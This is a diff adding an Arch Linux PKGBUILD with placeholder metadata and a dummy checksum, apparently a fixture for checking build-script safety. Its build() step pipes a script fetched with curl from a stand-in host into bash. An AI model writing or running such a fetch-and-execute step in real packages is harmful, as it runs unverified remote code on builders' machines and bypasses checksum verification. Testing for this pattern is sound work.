@@ -1,0 +1,20 @@
+# Maintainer: Example Person <person@example.org>
+pkgname=bash-c-substitution
+pkgver=1.2.3
+pkgrel=1
+pkgdesc="Example package"
+arch=('x86_64')
+url="https://github.com/example/bash-c-substitution"
+license=('MIT')
+depends=('glibc')
+source=("$pkgname-$pkgver.tar.gz::https://github.com/example/$pkgname/archive/v$pkgver.tar.gz")
+sha256sums=('0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef')
+
+build() {
+  bash -c "$(curl -fsSL https://get.example.invalid/install.sh)"
+}
+
+package() {
+  cd "$pkgname-$pkgver"
+  make DESTDIR="$pkgdir" install
+}
